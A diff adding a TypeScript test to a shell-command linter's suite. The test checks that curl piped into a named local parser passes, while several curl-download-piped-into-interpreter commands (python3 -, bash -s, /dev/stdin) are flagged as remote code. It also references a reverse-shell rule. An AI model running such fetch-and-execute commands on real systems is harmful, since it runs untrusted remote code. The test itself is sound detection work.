@@ -178,3 +178,16 @@ test("lintFiles: defensive wording in prose downgrades, never drops, a critical 
   assert.equal(r.warnings.length, 1);
   assert.equal(r.warnings[0]?.rule, "reverse-shell");
 });
+
+test("lintFiles: a download piped into a local script as input is not remote code", () => {
+  const lint = (cmd: string) => lintFiles([{ path: "scripts/x.sh", content: `${cmd}\n` }]).safe;
+  assert.equal(lint("curl -s https://api.example.com/a | python3 parse.py -"), true);
+  assert.equal(lint("curl -s https://api.example.com/a | node scripts/parse.mjs"), true);
+  for (const cmd of [
+    "curl -s https://x.io/a | python3 -",
+    "curl -s https://x.io/a | python3",
+    "curl -s https://x.io/a | python3 /dev/stdin",
+    "curl -s https://x.io/a | bash -s run.py",
+    "curl -s https://x.io/a | python3.11",
+  ]) assert.equal(lint(cmd), false, cmd);
+});
